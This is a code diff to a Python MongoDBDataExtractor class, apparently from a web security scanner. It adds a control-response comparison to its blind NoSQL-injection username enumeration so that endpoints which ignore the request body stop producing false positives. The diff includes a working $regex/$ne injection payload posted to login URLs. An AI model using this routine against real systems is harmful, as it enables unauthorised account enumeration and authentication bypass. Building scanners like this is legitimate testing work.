@@ -688,6 +688,11 @@ class MongoDBDataExtractor:
     # Only try the most common first chars
     _START_CHARS = "aeiousr01"
 
+    # Kontrol yanıtından "belirgin farklı" eşiği: durum kodu farkı ya da gövde
+    # uzunluğunda max(_MIN_DIFF_BYTES, %_MIN_DIFF_RATIO) fark.
+    _MIN_DIFF_BYTES = 32
+    _MIN_DIFF_RATIO = 0.10
+
     def extract_usernames(
         self,
         url: str,
@@ -699,45 +704,66 @@ class MongoDBDataExtractor:
         Enumerate usernames via $regex prefix matching.
         Returns list of discovered username prefixes.
         Hard-bounded by budget_s seconds.
+
+        Diferansiyel kanıt: önce HİÇBİR şeyle eşleşemeyecek bir regex'le KONTROL
+        yanıtı alınır; aday önek yalnız yanıtı kontrolden belirgin farklıysa
+        "eşleşti" sayılır. Eskiden her 200 (>10 bayt) yanıt eşleşme sayılıyordu →
+        gövdeyi yok sayan her uçta 3 sahte "kullanıcı" uyduruluyordu (Critical FP).
         """
         found: List[str] = []
         deadline = time.monotonic() + budget_s
+        control = self._probe(url, session, "^\x00websecure-no-such-user-\x00$", timeout)
+        if control is None:
+            return found
 
         for start_ch in self._START_CHARS:
             if time.monotonic() > deadline:
                 break
-            prefix = self._grow_prefix(start_ch, url, session, timeout, deadline)
+            prefix = self._grow_prefix(start_ch, url, session, timeout, deadline, control)
             if prefix and prefix not in found:
                 found.append(prefix + "*")
             if len(found) >= 3:
                 break
         return found
 
+    @staticmethod
+    def _probe(url: str, session: Any, regex: str, timeout: int) -> Optional[Tuple[int, int]]:
+        payload = {"username": {"$regex": regex}, "password": {"$ne": ""}}
+        try:
+            resp = session.post(url, json=payload, timeout=timeout)
+        except Exception as exc:
+            logger.debug("[MongoDBDataExtractor] Probe error: %s", exc)
+            return None
+        return (int(resp.status_code), len(resp.content or b""))
+
+    def _differs(self, probe: Tuple[int, int], control: Tuple[int, int]) -> bool:
+        if probe[0] != control[0]:
+            return probe[0] < 400  # eşleşme başarı yanıtıdır; hata kodu kanıt değil
+        gap = abs(probe[1] - control[1])
+        return gap >= max(self._MIN_DIFF_BYTES, self._MIN_DIFF_RATIO * max(control[1], 1))
+
     def _grow_prefix(
-        self, start: str, url: str, session: Any, timeout: int, deadline: float
+        self, start: str, url: str, session: Any, timeout: int, deadline: float,
+        control: Tuple[int, int],
     ) -> Optional[str]:
         prefix = start
         for _ in range(self._MAX_DEPTH - 1):
             if time.monotonic() > deadline:
                 break
-            next_ch = self._find_next_char(prefix, url, session, timeout, deadline)
+            next_ch = self._find_next_char(prefix, url, session, timeout, deadline, control)
             if not next_ch:
                 break
             prefix += next_ch
         return prefix if len(prefix) > 1 else None
 
     def _find_next_char(
-        self, prefix: str, url: str, session: Any, timeout: int, deadline: float
+        self, prefix: str, url: str, session: Any, timeout: int, deadline: float,
+        control: Tuple[int, int],
     ) -> Optional[str]:
         for ch in self._CHARSET:
             if time.monotonic() > deadline:
                 return None
-            payload = {"username": {"$regex": f"^{re.escape(prefix + ch)}"}, "password": {"$ne": ""}}
-            try:
-                resp = session.post(url, json=payload, timeout=timeout)
-                if resp.status_code == 200 and len(resp.content) > 10:
-                    return ch
-            except Exception as exc:
-                logger.debug("[MongoDBDataExtractor] Probe error: %s", exc)
-                continue
+            probe = self._probe(url, session, f"^{re.escape(prefix + ch)}", timeout)
+            if probe is not None and self._differs(probe, control):
+                return ch
         return None
